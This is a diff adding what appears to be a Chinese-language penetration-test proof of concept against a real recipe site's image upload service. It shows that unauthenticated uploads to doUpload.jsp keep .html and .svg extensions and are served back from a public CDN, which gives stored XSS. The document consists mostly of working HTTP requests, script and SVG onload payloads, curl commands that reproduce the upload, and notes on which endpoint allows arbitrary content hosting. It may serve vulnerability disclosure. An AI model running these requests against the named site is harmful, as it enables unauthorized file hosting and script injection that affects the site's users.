@@ -1,0 +1,40 @@
+### 1. 未授权上传 HTML（无鉴权）
+POST /Uploader/doUpload.jsp?imageType=dishes&sid=1 HTTP/1.1
+Host: upload.icaipu.cn
+Content-Type: multipart/form-data; boundary=----x
+
+------x
+Content-Disposition: form-data; name="file"; filename="xss.html"
+Content-Type: text/html
+
+<html><body><script>alert(document.domain)</script>XSS_MARK</body></html>
+------x--
+
+### 响应
+HTTP/1.1 200
+{"filename":"https://img.icaipu.cn/imglib/01/00/00/00/dishes/b553926b-520f-4880-818e-0a02cd58b9c0.html"}
+
+### 2. 回读：CDN 以 text/html 原样返回（存储型 XSS 成立）
+GET /imglib/01/00/00/00/dishes/b553926b-520f-4880-818e-0a02cd58b9c0.html HTTP/2
+Host: img.icaipu.cn
+
+HTTP/2 200
+content-type: text/html
+access-control-allow-origin: *
+... <html><body><script>alert(document.domain)</script>XSS_MARK</body></html>
+
+### 3. SVG 变体
+filename="x.svg"（内容 <svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>）
+→ 回读 content-type: image/svg+xml，顶层访问即执行内联脚本
+
+### 4. curl 等效
+curl -sS -X POST "http://<UPLOAD_IP>/Uploader/doUpload.jsp?imageType=dishes&sid=1" \
+  -H "Host: upload.icaipu.cn" \
+  -F 'file=@xss.html;filename=xss.html;type=text/html'
+
+curl -sS -D- "<返回的 filename URL>" -o got.html && cmp xss.html got.html && echo SAME
+
+### 5. 端点差异（重要）
+- doUpload.jsp        → 保留原扩展名（.html/.svg/.jsp 均可）→ 可做 XSS / 任意内容托管
+- doUploadDish.jsp    → 扩展名强制改 .png，回读 image/png → 只算任意文件写入
+- 两者落地均为阿里云 OSS imglib 桶 + CDN 公网可读；OSS 不解析 JSP，故不构成 RCE
